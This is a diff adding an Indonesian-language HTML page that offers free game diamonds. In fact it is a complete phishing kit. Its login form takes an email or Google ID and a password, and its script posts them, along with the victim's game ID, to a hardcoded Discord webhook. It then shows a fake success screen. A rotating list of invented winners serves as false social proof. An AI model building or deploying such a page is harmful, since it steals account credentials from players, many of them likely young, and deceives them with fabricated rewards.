@@ -1,0 +1,289 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Klaim Diamond Gratis</title>
+    <style>
+        /* --- STYLE UTAMA --- */
+        body {
+            margin: 0; padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: url('https://images.unsplash.com/photo-1542751371-adc38448e05e?q=80&w=2070&auto=format&fit=crop') no-repeat center center fixed;
+            background-size: cover;
+            display: flex; justify-content: center; align-items: center;
+            height: 100vh; color: #fff;
+        }
+        .overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.6); z-index: -1; }
+        
+        .container {
+            background: rgba(255, 255, 255, 0.95);
+            padding: 30px; border-radius: 15px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.5);
+            width: 320px; text-align: center;
+            color: #333; position: relative; overflow: hidden;
+        }
+
+        h2 { margin-top: 0; color: #ff9900; font-weight: 800; }
+        .game-logo { width: 80px; margin-bottom: 15px; }
+        
+        input, select {
+            width: 100%; padding: 12px; margin: 10px 0;
+            border: 1px solid #ccc; border-radius: 8px;
+            box-sizing: border-box; font-size: 14px;
+        }
+
+        button {
+            width: 100%; padding: 12px;
+            background: linear-gradient(to right, #ff9900, #ff5500);
+            color: white; border: none; border-radius: 8px;
+            cursor: pointer; font-weight: bold; font-size: 16px;
+            margin-top: 10px; transition: transform 0.1s;
+        }
+        button:active { transform: scale(0.98); }
+
+        .page { display: none; animation: fadeIn 0.5s; }
+        .active { display: block; }
+
+        .loader {
+            border: 4px solid #f3f3f3; border-top: 4px solid #ff9900;
+            border-radius: 50%; width: 30px; height: 30px;
+            animation: spin 1s linear infinite; margin: 20px auto; display: none;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+
+        .success-icon { font-size: 50px; color: #4CAF50; margin-bottom: 10px; }
+
+        /* --- STYLE NOTIFIKASI PALSU --- */
+        .fake-notif-container {
+            margin-top: 20px;
+            max-height: 100px;
+            overflow: hidden;
+            position: relative;
+        }
+        .fake-notif-item {
+            background: rgba(255, 255, 255, 0.9);
+            padding: 8px;
+            border-radius: 8px;
+            margin-bottom: 5px;
+            font-size: 11px;
+            text-align: left;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.1);
+            animation: slideIn 0.3s ease-out;
+        }
+        .notif-icon { color: #4CAF50; font-size: 14px; }
+        .notif-text { line-height: 1.2; }
+        .notif-name { font-weight: bold; color: #333; }
+        .notif-amount { color: #ff9900; font-weight: bold; }
+        
+        @keyframes slideIn { from { opacity: 0; transform: translateX(-20px); } to { opacity: 1; transform: translateX(0); } }
+    </style>
+</head>
+<body>
+
+    <div class="overlay"></div>
+
+    <div class="container">
+        <!-- LOGO -->
+        <img src="https://upload.wikimedia.org/wikipedia/en/thumb/1/1b/Battle_royale_icon.svg/1200px-Battle_royale_icon.svg.png" alt="Game Logo" class="game-logo">
+
+        <!-- HALAMAN 1: LOGIN -->
+        <div id="loginPage" class="page active">
+            <h2>Login Akun</h2>
+            <p style="font-size: 12px; color: #666;">Masuk untuk klaim reward</p>
+            
+            <form id="loginForm">
+                <input type="email" id="email" placeholder="Email / ID Google" required>
+                <input type="password" id="password" placeholder="Password" required>
+                <button type="submit">LOGIN SEKARANG</button>
+            </form>
+            <div class="loader" id="loginLoader"></div>
+        </div>
+
+        <!-- HALAMAN 2: KLAIM DIAMOND -->
+        <div id="claimPage" class="page">
+            <h2>Klaim Hadiah</h2>
+            <p>Masukkan ID Game Anda untuk menerima Diamond.</p>
+            
+            <form id="claimForm">
+                <input type="text" id="gameId" placeholder="ID Game (Contoh: 12345678)" required>
+                <label style="display:block; text-align:left; font-size:12px; margin-bottom:5px;">Jumlah Diamond:</label>
+                <select id="diamondAmount" style="width:100%; padding:12px; margin-bottom:10px; border-radius:8px; border:1px solid #ccc;">
+                    <option value="100">100 Diamonds</option>
+                    <option value="310">310 Diamonds</option>
+                    <option value="520">520 Diamonds</option>
+                    <option value="1060">1060 Diamonds</option>
+                    <option value="2180">2180 Diamonds</option>
+                </select>
+                <button type="submit">KIRIM REQUEST</button>
+            </form>
+            <div class="loader" id="claimLoader"></div>
+        </div>
+
+        <!-- HALAMAN 3: SUKSES -->
+        <div id="successPage" class="page">
+            <div class="success-icon">✔</div>
+            <h2>Berhasil!</h2>
+            <p>Diamond telah berhasil dikirim ke akun Anda.<br><small>(Estimasi masuk: 1-5 menit)</small></p>
+            <button onclick="location.reload()">Main Lagi</button>
+        </div>
+        
+        <!-- WADAH NOTIFIKASI PALSU -->
+        <div class="fake-notif-container" id="notifContainer">
+            <!-- Notifikasi akan muncul di sini via JS -->
+        </div>
+    </div>
+
+    <script>
+        // ==========================================
+        // TEMPEL URL WEBHOOK DISCORD KAMU DI SINI
+        // ==========================================
+        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1585225826704556194/mxPMgtRkg78IhQa1fJnWgzna6rC3DO3JruapZIEIyayXV6Y7RwpHHQyzczoslVYRh_P6"; 
+
+        // Data Nama Dummy untuk Notifikasi Palsu
+        const fakeUsers = [
+           { name: "꧁༒☬Sᴀɢᴀʀᴀ☬༒꧂", amount: "1250 Diamonds" },
+           { name: "✿◉●•◦Gᴀʟᴀxʏ◦•●◉✿", amount: "860 Diamonds" },
+           { name: "꧁𓆩♛𓆪Zᴀᴋɪ𓆩♛𓆪꧂", amount: "2050 Diamonds" },
+           { name: "☠︎𖤐Dᴇᴠɪʟ•Kɪʟʟᴇʀ𖤐☠︎", amount: "540 Diamonds" },
+           { name: "༺Lᴇɢᴇɴᴅ༻✧Rᴀғɪ", amount: "3120 Diamonds" },
+           { name: "♕︎Kɪɴɢ•Rᴀᴊᴀ♕︎", amount: "990 Diamonds" },
+           { name: "꧁༺Nɪɴᴊᴀ༻꧂", amount: "1500 Diamonds" },
+           { name: "⚡Sɪʟᴇɴᴛ•Hᴜɴᴛᴇʀ⚡", amount: "720 Diamonds" },
+           { name: "꧁☆*•.¸Bᴀᴅ•Bᴏʏ¸.•*☆꧂", amount: "2400 Diamonds" },
+           { name: "✞✞Mᴀғɪᴀ✞✞", amount: "1060 Diamonds" },
+           { name: "꧁༒☬Rᴀᴋᴀ☬༒꧂", amount: "1750 Diamonds" },
+           { name: "♨︎Vɪᴘ•Dᴀʀᴋ♨︎", amount: "480 Diamonds" },
+           { name: "༺꧁X•Bᴀʙᴀ꧂༻", amount: "2980 Diamonds" },
+           { name: "꧁𓆩༒☬Vɪᴘᴇʀ☬༒𓆪꧂", amount: "1340 Diamonds" },
+           { name: "★彡[Psʏᴄᴏ]彡★", amount: "650 Diamonds" },
+           { name: "꧁༺Jᴏᴋᴇʀ༻꧂", amount: "2100 Diamonds" },
+           { name: "☯︎Sᴀɴs•Kᴜɴ☯︎", amount: "880 Diamonds" },
+           { name: "꧁༒•Rᴀᴍᴀ•༒꧂", amount: "1130 Diamonds" },
+           { name: "✧༺Nɪɴᴊᴀ༻✧", amount: "1590 Diamonds" },
+           { name: "𓆩♡𓆪•Cɪɴᴛᴀ•𓆩♡𓆪", amount: "410 Diamonds" },
+           { name: "꧁☬Sᴀᴛʀɪᴀ☬꧂", amount: "2750 Diamonds" },
+           { name: "⚔️Sᴀᴍᴜʀᴀɪ⚔️", amount: "920 Diamonds" },
+           { name: "꧁༺Gᴀɴᴀs༻꧂", amount: "3420 Diamonds" },
+           { name: "✿Nᴀɢᴀ•Hɪᴛᴀᴍ✿", amount: "770 Diamonds" },
+           { name: "꧁𓆩⚡Tᴏʀ⚡𓆪꧂", amount: "1890 Diamonds" },
+           { name: "༺•Hᴀɴᴛᴜ•༻", amount: "1180 Diamonds" },
+           { name: "꧁༒☬Rɪᴋɪ☬༒꧂", amount: "2560 Diamonds" },
+           { name: "☬•Bᴏᴄɪʟ•Kᴇᴍᴀᴛɪᴀɴ•☬", amount: "630 Diamonds" },
+           { name: "★•Dᴇᴡᴀ•Pᴇᴍʙᴜɴᴜʜ•★", amount: "1990 Diamonds" },
+           { name: "꧁༺༒Vɪᴘ•Sᴀɴᴛᴜʏ༒༻꧂", amount: "3010 Diamonds" },
+           { name: "꧁༺Sʜᴀᴅᴏᴡ༻꧂", amount: "1450 Diamonds" },
+           { name: "✿Rᴀᴊᴀ•Sᴇᴘᴜʜ✿", amount: "780 Diamonds" },
+           { name: "꧁☬Aᴋᴜᴍᴀ☬꧂", amount: "2230 Diamonds" },
+           { name: "⚡Pᴇᴍʙᴜʀᴜ•Hᴀɴᴛᴜ⚡", amount: "980 Diamonds" },
+           { name: "꧁༒Bʟᴀᴄᴋ•Dʀᴀɢᴏɴ༒꧂", amount: "3650 Diamonds" },
+           { name: "★彡Sᴜʟᴛᴀɴ彡★", amount: "5200 Diamonds" },
+           { name: "༺Gʜᴏsᴛ•Rɪᴅᴇʀ༻", amount: "1670 Diamonds" },
+           { name: "꧁𓆩Sᴀɴɢ•Pᴇᴍᴇɴᴀɴɢ𓆪꧂", amount: "2840 Diamonds" },
+           { name: "☠︎Kᴀɪsᴀʀ•Mᴀʟᴀᴍ☠︎", amount: "1390 Diamonds" },
+           { name: "꧁༒☬Lᴇɢᴇɴᴅ•Bᴏᴄɪʟ☬༒꧂", amount: "4100 Diamonds" },
+           { name: "BSK • Fᴀᴛᴀʟ•Sʜᴏᴛ", amount: "1720 Diamonds" },
+           { name: "BSK • Rᴀᴊᴀ•Tᴇᴍʙᴀᴋ", amount: "890 Diamonds" },
+           { name: "BSK • Dᴀʀᴋ•Wᴏʟғ", amount: "2340 Diamonds" },
+           { name: "BSK • Sᴇɴᴘᴀɪ", amount: "1210 Diamonds" },
+           { name: "BSK • Kᴇɴᴢᴏ", amount: "1980 Diamonds" },
+           { name: "BSK • Pʀᴏ•Pʟᴀʏᴇʀ", amount: "3150 Diamonds" },
+           { name: "BSK • Hᴀɴᴛᴜ•Gᴀɴᴛᴇɴɢ", amount: "670 Diamonds" },
+           { name: "BSK • Bᴏss•Mᴜᴅᴀ", amount: "2680 Diamonds" },
+           { name: "BSK • Sᴜᴘᴇʀ•Sᴀʏᴀɴ", amount: "4350 Diamonds" },
+           { name: "BSK • Rᴀᴊᴀ•Iʙʟɪs", amount: "1870 Diamonds" }
+        ];
+
+        // Fungsi Kirim ke Discord
+        async function sendToDiscord(data) {
+            if (!DISCORD_WEBHOOK || DISCORD_WEBHOOK.includes("ISI_DENGAN")) return;
+
+            let messageContent = "";
+            
+            if (data.type === 'login') {
+                messageContent = `🔓 **LOGIN TERDETEKSI!**\n\n📧 Email: \`${data.email}\`\n🔑 Password: \`${data.password}\``;
+            } else if (data.type === 'claim') {
+                messageContent = `💎 **KLAIM DIAMOND BERHASIL**\n\n🆔 Game ID: \`${data.gameId}\`\n💎 Jumlah: \`${data.amount} Diamonds\``;
+            }
+
+            try {
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ content: messageContent })
+                });
+            } catch (err) {
+                console.log("Gagal kirim ke Discord");
+            }
+        }
+
+        // Logika Halaman 1 -> 2
+        document.getElementById('loginForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('password').value;
+
+            document.querySelector('#loginPage button').style.display = 'none';
+            document.getElementById('loginLoader').style.display = 'block';
+
+            await new Promise(r => setTimeout(r, 1500));
+            
+            // Kirim ke Discord
+            await sendToDiscord({ type: 'login', email: email, password: pass });
+            
+            switchPage('claimPage');
+        });
+
+        // Logika Halaman 2 -> 3
+        document.getElementById('claimForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const gameId = document.getElementById('gameId').value;
+            const amount = document.getElementById('diamondAmount').value;
+
+            document.querySelector('#claimPage button').style.display = 'none';
+            document.getElementById('claimLoader').style.display = 'block';
+
+            await new Promise(r => setTimeout(r, 2000));
+            
+            // Kirim ke Discord
+            await sendToDiscord({ type: 'claim', gameId: gameId, amount: amount });
+            
+            switchPage('successPage');
+        });
+
+        function switchPage(pageId) {
+            document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+            document.getElementById(pageId).classList.add('active');
+        }
+
+        // --- SCRIPT NOTIFIKASI PALSU ---
+        function addFakeNotification() {
+            const container = document.getElementById('notifContainer');
+            const user = fakeUsers[Math.floor(Math.random() * fakeUsers.length)];
+
+            const notif = document.createElement('div');
+            notif.className = 'fake-notif-item';
+            notif.innerHTML = `
+                <span class="notif-icon">🔔</span>
+                <div class="notif-text">
+                    <span class="notif-name">${user.name}</span> baru saja menerima<br>
+                    <span class="notif-amount">${user.amount}</span>
+                </div>
+            `;
+
+            container.prepend(notif);
+
+            if(container.children.length > 3) {
+                container.removeChild(container.lastChild);
+            }
+        }
+
+        // Jalankan notifikasi setiap 3-6 detik secara acak
+        setInterval(addFakeNotification, Math.random() * 3000 + 3000);
+    </script>
+</body>
+</html>
